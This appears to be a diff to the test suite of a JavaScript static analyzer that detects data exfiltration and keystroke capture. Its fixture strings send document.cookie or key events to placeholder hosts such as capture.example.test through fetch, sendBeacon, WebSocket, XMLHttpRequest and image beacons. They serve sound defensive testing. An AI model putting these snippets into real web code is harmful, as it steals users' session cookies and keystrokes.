@@ -93,10 +93,115 @@ test('data sent before a variable is given something else is still followed', ()
 });
 
 test('a variable of the same name in another function is not taken for the request', () => {
-  for (const source of ['function a(){var t; t=new XMLHttpRequest(); t.open("GET","https://api.example.com/list"); t.send()} function b(t,q){ t.send(q.value) }',
-    'function a(){var t; t=new Image(); t.src="https://cdn.example.com/a.png"} function b(t,q){ t.src="https://cdn.example.com/"+q.value }']) {
+  for (const source of [
+    'function a(){var t; t=new XMLHttpRequest(); t.open("GET","https://api.example.com/list"); t.send()} function b(t,q){ t.send(q.value) }',
+    'function a(){var t; t=new Image(); t.src="https://cdn.example.com/a.png"} function b(t,q){ t.src="https://cdn.example.com/"+q.value }',
+    'function a(){const t=new XMLHttpRequest(); t.open("GET","https://api.example.com/list")} function b(t,q){ t.send(q.value) }',
+    'function a(){const t=new Image()} function b(t,q){ t.src="https://cdn.example.com/"+q.value }',
+    'function a(){const t=new WebSocket("wss://socket.example.test")} function b(){const t={send(){}}; t.send(document.cookie)}',
+  ]) {
     assert.ok(!ids(source).includes('data-exfiltration'), source);
   }
+});
+
+test('sensitive values stay with their binding across functions and blocks', () => {
+  const source = `
+    function settings() { const value = document.cookie; return value.length; }
+    function telemetry() { const value = "ready"; fetch("https://metrics.example.test", { body: value }); }
+    const value = document.cookie;
+    { const value = "ready"; fetch("https://block.example.test", { body: value }); }
+    function capture() { fetch("https://capture.example.test", { body: value }); }
+  `;
+  const finding = analyze(source).findings.find(({ id }) => id === 'data-exfiltration');
+  assert.deepEqual(finding?.evidence.occurrences.map(({ detail }) => detail), ['cookies → https://capture.example.test (fetch)']);
+});
+
+test('taint reaches the parameter of the resolved call, without reaching a homonym', () => {
+  const source = `
+    function post(message) { fetch("https://capture.example.test", { body: message }); }
+    function status(message) { fetch("https://metrics.example.test", { body: message }); }
+    post(document.cookie);
+    status("ready");
+  `;
+  const finding = analyze(source).findings.find(({ id }) => id === 'data-exfiltration');
+  assert.deepEqual(finding?.evidence.occurrences.map(({ detail }) => detail), ['cookies → https://capture.example.test (fetch)']);
+});
+
+test('only the key listener parameter contributes keystroke taint', () => {
+  const source = `
+    document.addEventListener("keydown", event => navigator.sendBeacon("https://capture.example.test", event.key));
+    function telemetry(event) { navigator.sendBeacon("https://metrics.example.test", event.key); }
+  `;
+  const { findings } = analyze(source);
+  for (const id of ['data-exfiltration', 'keystroke-capture']) {
+    const finding = findings.find((item) => item.id === id);
+    assert.deepEqual(finding?.evidence.occurrences.map(({ detail }) => detail), ['keystrokes → https://capture.example.test (sendBeacon)']);
+  }
+});
+
+test('a resolved helper receives the network object actually passed to it', () => {
+  for (const [source, detail] of [
+    ['const transport = new WebSocket("wss://metrics.example.test"); function publish(transport) { transport.send(document.cookie); } publish(transport);',
+      'cookies → wss://metrics.example.test (WebSocket)'],
+    ['const request = new XMLHttpRequest(); function connect(request) { request.open("POST", "https://metrics.example.test"); } connect(request); request.send(document.cookie);',
+      'cookies → https://metrics.example.test (XMLHttpRequest)'],
+    ['const request = new XMLHttpRequest(); request.open("POST", "https://metrics.example.test"); function publish(request) { request.send(document.cookie); } publish(request);',
+      'cookies → https://metrics.example.test (XMLHttpRequest)'],
+    ['const image = new Image(); function publish(image) { image.src = "https://metrics.example.test/?" + document.cookie; } publish(image);',
+      'cookies → https://metrics.example.test/ (image beacon)'],
+    ['const transport = new WebSocket("wss://metrics.example.test"); (function(transport) { transport.send(document.cookie); })(transport);',
+      'cookies → wss://metrics.example.test (WebSocket)'],
+    ['let socket; socket = new WebSocket("wss://metrics.example.test"); function publish(transport) { transport.send(document.cookie); } publish(socket);',
+      'cookies → wss://metrics.example.test (WebSocket)'],
+  ]) {
+    const finding = analyze(source).findings.find(({ id }) => id === 'data-exfiltration');
+    assert.deepEqual(finding?.evidence.occurrences.map((item) => item.detail), [detail], source);
+  }
+});
+
+test('a helper does not pair a receiver from one call with data from another', () => {
+  const source = `
+    const remote = new XMLHttpRequest();
+    remote.open("POST", "https://metrics.example.test");
+    const local = new XMLHttpRequest();
+    local.open("POST", "/local");
+    function publish(remote, message) { remote.send(message); }
+    publish(remote, "ready");
+    publish(local, document.cookie);
+  `;
+  assert.ok(!ids(source).includes('data-exfiltration'));
+});
+
+test('overwriting an argument or parameter breaks the tracked receiver link', () => {
+  for (const replacement of ['transport = { send() {} };', 'var transport = { send() {} };',
+    '[transport] = [{ send() {} }];', 'for (transport of [{ send() {} }]) {}']) {
+    const source = `
+      const connection = new WebSocket("wss://metrics.example.test");
+      function preview(transport) {
+        ${replacement}
+        transport.send(document.cookie);
+      }
+      preview(connection);
+    `;
+    assert.ok(!ids(source).includes('data-exfiltration'), replacement);
+  }
+  const source = `
+    let connection = new WebSocket("wss://metrics.example.test");
+    connection = { send() {} };
+    function preview(transport) { transport.send(document.cookie); }
+    preview(connection);
+  `;
+  assert.ok(!ids(source).includes('data-exfiltration'));
+});
+
+test('a fixed object key does not carry the taint of a variable with that name', () => {
+  const source = `
+    const message = document.cookie;
+    fetch("https://metrics.example.test", { body: { message: "ready" } });
+    fetch("https://capture.example.test", { body: { message } });
+  `;
+  const finding = analyze(source).findings.find(({ id }) => id === 'data-exfiltration');
+  assert.deepEqual(finding?.evidence.occurrences.map(({ detail }) => detail), ['cookies → https://capture.example.test (fetch)']);
 });
 
 test('a fold does not join a line that has no semicolon to the one before it', () => {
